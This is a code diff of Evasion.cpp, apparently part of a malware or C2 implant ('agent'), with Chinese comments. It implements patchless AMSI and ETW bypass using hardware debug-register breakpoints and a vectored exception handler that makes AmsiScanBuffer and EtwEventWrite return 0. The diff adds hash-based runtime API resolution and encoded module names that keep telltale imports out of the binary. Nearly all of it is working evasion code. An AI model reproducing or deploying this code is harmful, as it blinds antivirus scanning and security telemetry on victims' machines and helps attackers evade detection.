@@ -1,18 +1,21 @@
 // ============================================================================
 // Evasion.cpp —— patchless AMSI / ETW 抑制（硬件断点 + VEH）
 //
-// 与"往 ntdll/amsi 的代码段写字节"的区别：一个字节都不改 -> 过代码段完整性校验，
-// 且不产生"写代码段"的内核事件。
+// 一个字节都不改代码段 -> 过完整性校验，且不产生"写代码段"的内核事件。
 //   DR0 = ntdll!EtwEventWrite，DR1 = amsi!AmsiScanBuffer（执行断点，命中在函数入口前）
 //   VEH 收到 EXCEPTION_SINGLE_STEP 时把 RIP 改成返回地址、RSP+8、RAX=0
 //   -> 相当于"函数被调用后立刻返回 0"。
 //
 // 调试寄存器是每线程的，而 SetThreadContext 不能作用于调用者自己：
-// 这里起一个辅助线程，通过线程句柄修改**主线程**的 CONTEXT（主线程阻塞在
+// 起一个辅助线程，通过线程句柄改**主线程**的 CONTEXT（主线程阻塞在
 // WaitForSingleObject，醒来时 DR 已生效）。
 //
-// 构建条件：IAT Hiding 构建没有这些 Win32 导入，整份实现退化为桩函数
-// （PatchlessAmsiEtw 返回 FALSE -> 调用方自动退回字节补丁）。
+// 设计约束（踩过的坑）：本文件不留任何静态 Win32 导入。
+// 交叉 clang(--target=mingw) 与 Debian 的 mingw g++ 链接 spec 不一致时
+// __imp_GetThreadContext 之类会解析失败；agent 其余部分本来就是运行时解析，
+// 这里也照做（按 djb2 哈希从 kernel32 / kernelbase 取）。
+//
+// 构建条件：x64 且未关闭；x86 / IAT Hiding 构建退化为桩（调用方自动走字节补丁）。
 // ============================================================================
 
 #include <windows.h>
@@ -22,8 +25,23 @@
 #include "utils.h"
 
 #if defined(_WIN64) && !defined(IAT_HIDING) && !defined(NO_AMSI_ETW_PATCH) && !defined(LEGACY_AMSI_BYTEPATCH)
-/* 只实现 x64：32 位 CONTEXT 里的字段是 Eip/Esp/Eax，且 DR 断点在 Wow64 下行为不同；
-   x86 构建直接退化为桩 -> 调用方自动走字节补丁。 */
+
+/* ---- 运行时解析的线程 API（不产生导入表条目） ---- */
+typedef HANDLE (WINAPI* pfnOpenThread)(DWORD, BOOL, DWORD);
+typedef BOOL   (WINAPI* pfnGetThreadContext)(HANDLE, LPCONTEXT);
+typedef BOOL   (WINAPI* pfnSetThreadContext)(HANDLE, CONST CONTEXT*);
+typedef DWORD  (WINAPI* pfnGetCurrentThreadId)(void);
+typedef HANDLE (WINAPI* pfnCreateThread)(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
+typedef DWORD  (WINAPI* pfnWaitForSingleObject)(HANDLE, DWORD);
+typedef BOOL   (WINAPI* pfnCloseHandle)(HANDLE);
+
+static pfnOpenThread          pOpenThread          = NULL;
+static pfnGetThreadContext    pGetThreadContext    = NULL;
+static pfnSetThreadContext    pSetThreadContext    = NULL;
+static pfnGetCurrentThreadId  pGetCurrentThreadId  = NULL;
+static pfnCreateThread        pCreateThread        = NULL;
+static pfnWaitForSingleObject pWaitForSingleObject = NULL;
+static pfnCloseHandle         pCloseHandle         = NULL;
 
 static PVOID g_EtwTarget  = NULL;
 static PVOID g_AmsiTarget = NULL;
@@ -31,8 +49,49 @@ static PVOID g_VehHandle  = NULL;
 static volatile LONG g_Hits = 0;
 
 typedef PVOID (NTAPI* pfnRtlAddVectoredExceptionHandler)(ULONG, PVOID);
-
 static pfnRtlAddVectoredExceptionHandler pRtlAddVEH = NULL;
+
+/* 先从 kernel32 取，取不到再试 kernelbase（模块名用 HdChrA 编码，二进制里无明文） */
+static PVOID ResolveApi(HMODULE hK32, HMODULE hKBase, ULONG hash)
+{
+	PVOID p = NULL;
+	if (hK32)
+		p = GetSymbolAddress(hK32, hash);
+	if (!p && hKBase)
+		p = GetSymbolAddress(hKBase, hash);
+	return p;
+}
+
+static BOOL ResolveThreadApis(void)
+{
+	HMODULE hK32 = GetModuleAddress(HASH_LIB_KERNEL32);
+	if (!hK32)
+		return FALSE;
+
+	HMODULE hKBase = NULL;
+	{
+		char name[16];
+		name[0]  = HdChrA('k'); name[1]  = HdChrA('e'); name[2]  = HdChrA('r');
+		name[3]  = HdChrA('n'); name[4]  = HdChrA('e'); name[5]  = HdChrA('l');
+		name[6]  = HdChrA('b'); name[7]  = HdChrA('a'); name[8]  = HdChrA('s');
+		name[9]  = HdChrA('e'); name[10] = HdChrA('.'); name[11] = HdChrA('d');
+		name[12] = HdChrA('l'); name[13] = HdChrA('l'); name[14] = 0;
+		for (int i = 0; i < 14; i++)
+			name[i] = HdChrA(name[i]);
+		hKBase = ApiWin->LoadLibraryA(name);
+	}
+
+	pOpenThread          = (pfnOpenThread)ResolveApi(hK32, hKBase, HASH_FUNC_OPENTHREAD);
+	pGetThreadContext    = (pfnGetThreadContext)ResolveApi(hK32, hKBase, HASH_FUNC_GETTHREADCONTEXT);
+	pSetThreadContext    = (pfnSetThreadContext)ResolveApi(hK32, hKBase, HASH_FUNC_SETTHREADCONTEXT);
+	pGetCurrentThreadId  = (pfnGetCurrentThreadId)ResolveApi(hK32, hKBase, HASH_FUNC_GETCURRENTTHREADID);
+	pCreateThread        = (pfnCreateThread)ResolveApi(hK32, hKBase, HASH_FUNC_CREATETHREAD);
+	pWaitForSingleObject = (pfnWaitForSingleObject)ResolveApi(hK32, hKBase, HASH_FUNC_WAITFORSINGLEOBJECT);
+	pCloseHandle         = (pfnCloseHandle)ResolveApi(hK32, hKBase, HASH_FUNC_CLOSEHANDLE);
+
+	return pOpenThread && pGetThreadContext && pSetThreadContext && pGetCurrentThreadId &&
+	       pCreateThread && pWaitForSingleObject && pCloseHandle;
+}
 
 static DWORD WINAPI ArmWorker(LPVOID param)
 {
@@ -41,7 +100,7 @@ static DWORD WINAPI ArmWorker(LPVOID param)
 	memset(&ctx, 0, sizeof(ctx));
 	ctx.ContextFlags = CONTEXT_DEBUG_REGISTERS;
 
-	if (!GetThreadContext(hTarget, &ctx))
+	if (!pGetThreadContext(hTarget, &ctx))
 		return 1;
 
 	if (g_EtwTarget) {
@@ -53,23 +112,23 @@ static DWORD WINAPI ArmWorker(LPVOID param)
 		ctx.Dr7 |= 0x4;                 /* L1 = 1，局部断点 1 使能 */
 	}
 
-	SetThreadContext(hTarget, &ctx);
+	pSetThreadContext(hTarget, &ctx);
 	return 0;
 }
 
 static VOID ArmCurrentThread(void)
 {
-	HANDLE hSelf = OpenThread(THREAD_GET_CONTEXT | THREAD_SET_CONTEXT | THREAD_SUSPEND_RESUME,
-	                          FALSE, GetCurrentThreadId());
+	HANDLE hSelf = pOpenThread(THREAD_GET_CONTEXT | THREAD_SET_CONTEXT | THREAD_SUSPEND_RESUME,
+	                           FALSE, pGetCurrentThreadId());
 	if (!hSelf)
 		return;
 
-	HANDLE hWorker = CreateThread(NULL, 0, ArmWorker, hSelf, 0, NULL);
+	HANDLE hWorker = pCreateThread(NULL, 0, ArmWorker, hSelf, 0, NULL);
 	if (hWorker) {
-		WaitForSingleObject(hWorker, 2000);
-		CloseHandle(hWorker);
+		pWaitForSingleObject(hWorker, 2000);
+		pCloseHandle(hWorker);
 	}
-	CloseHandle(hSelf);
+	pCloseHandle(hSelf);
 }
 
 static LONG NTAPI VexHandler(PEXCEPTION_POINTERS pEx)
@@ -99,7 +158,7 @@ ULONG PatchlessGetHitCount(void)
 BOOL PatchlessAmsiEtw(void)
 {
 	HMODULE hNtdll = GetModuleAddress(HASH_LIB_NTDLL);
-	if (!hNtdll)
+	if (!hNtdll || !ResolveThreadApis())
 		return FALSE;
 
 	pRtlAddVEH = (pfnRtlAddVectoredExceptionHandler)ApiWin->GetProcAddress(hNtdll, "RtlAddVectoredExceptionHandler");
@@ -136,7 +195,7 @@ BOOL PatchlessAmsiEtw(void)
 
 #else   /* x86 / IAT Hiding / 关闭 / 旧字节补丁构建：退化为桩 */
 
-BOOL  PatchlessAmsiEtw(void)    { return FALSE; }
+BOOL  PatchlessAmsiEtw(void)     { return FALSE; }
 ULONG PatchlessGetHitCount(void) { return 0; }
 
 #endif
